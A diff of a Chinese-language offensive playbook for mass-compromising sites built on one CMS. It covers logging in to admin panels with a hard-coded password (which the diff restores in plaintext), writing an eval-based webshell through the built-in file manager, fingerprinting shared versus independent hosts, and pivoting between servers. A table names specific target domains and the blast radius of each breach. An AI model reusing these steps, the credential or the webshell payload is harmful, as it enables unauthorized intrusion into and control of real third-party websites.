@@ -38,14 +38,14 @@ LIKE 长度枚举: userid=`_________`(n 个 `_`) → 仅命中长度 n 的用户
 
 ## 4. 同盘批量横向菜谱(已控一台后台之后)
 1. DB: `SELECT DISTINCT siteurl FROM zz_arctype WHERE siteurl<>''` → 落盘 URL 列表。
-2. 每 URL(限速/抽样): soft cookie + `POST /zzadmin/login.php` `userid=admin&pwd=<REDACTED>
+2. 每 URL(限速/抽样): soft cookie + `POST /zzadmin/login.php` `userid=admin&pwd=qq123123&dopost=login`。
 3. HIT → 收 `JZuserid`/`JZLoginTime`/`PHPSESSID` jar。
 4. `POST /zzadmin/file_manage_control.php`:
    `fmdo=edit&activepath=/plugins&filename=mass_qz.php&str=<?php echo "MASS|".md5(1); if(isset($_POST["qz"]))eval($_POST["qz"]); ?>`
 5. 验证 `GET/POST /plugins/mass_qz.php`。
 6. **指纹**: 马内 `echo getcwd()."|".($_SERVER["SERVER_ADDR"]??"");`
    - 全员 cwd=`/www/wwwroot/365jianzhan/plugins` + 多 38.6/38.173 出口 IP ⇒ **同盘集群**, 报「控了 N 域名」可以, 别报「N 台独立主机」。
-   - cwd 变成 `…/365jianzhan222/…` 或 `…/107.148.73.165/…` 或 DB user/version 变 ⇒ **独立机**, 优先深挖。
+   - cwd 变成 `…/365jianzhan222/…` 或 `…/203.0.113.165/…` 或 DB user/version 变 ⇒ **独立机**, 优先深挖。
 
 实证量级(scjzgc 簇): ~1976 unique siteurl; 抽样 80 → 79 shell 同盘。
 
@@ -62,7 +62,7 @@ LIKE 长度枚举: userid=`_________`(n 个 `_`) → 仅命中长度 n 的用户
 
 ## 6. 跳板注意
 - 母舰 HTTPS 可能挂、HTTP 活; 外站同理先试 http。
-- 从 SCJ 打 monroe: 必须 `Host: www.monroediary.com`; 裸 `http://38.14.14.77/` 可能是默认页/别的 vhost。
+- 从 SCJ 打 monroe: 必须 `Host: www.monroediary.com`; 裸 `http://192.0.2.77/` 可能是默认页/别的 vhost。
 - 本机 MySQL 通 ≠ 能连邻站 3306(`Host 'x' is not allowed` 或 **connect timeout**——38.14 段常直接超时，不是只 ACL 文案)。
 - kitp 反代不能替代 CF 登录墙/520 自愈。
 - `open_basedir`（如 `/www/wwwroot/365jianzhan/:/tmp/`）下 `scandir('/www/wwwroot')` 失败；`ini_set('open_basedir','')` 无效。别指望列邻站文档根。
@@ -92,6 +92,6 @@ foreach (glob('/tmp/sess_*') as $f) {
 | 目标 | 盘 | 一破影响 |
 |------|----|----------|
 | weihuaglass + 588kszy | **共享** `365jianzhan222` | 任一同盘 shell/密 → 双杀 |
-| monroediary | `107.148.73.165` 簇（~83） | 仅该盘 |
-| czsdwgg | `107.148.230.244` 簇（~108） | 仅该盘 |
+| monroediary | `203.0.113.165` 簇（~83） | 仅该盘 |
+| czsdwgg | `192.0.2.244` 簇（~108） | 仅该盘 |
 无密主链见 `references/independent-station-rce.md`。
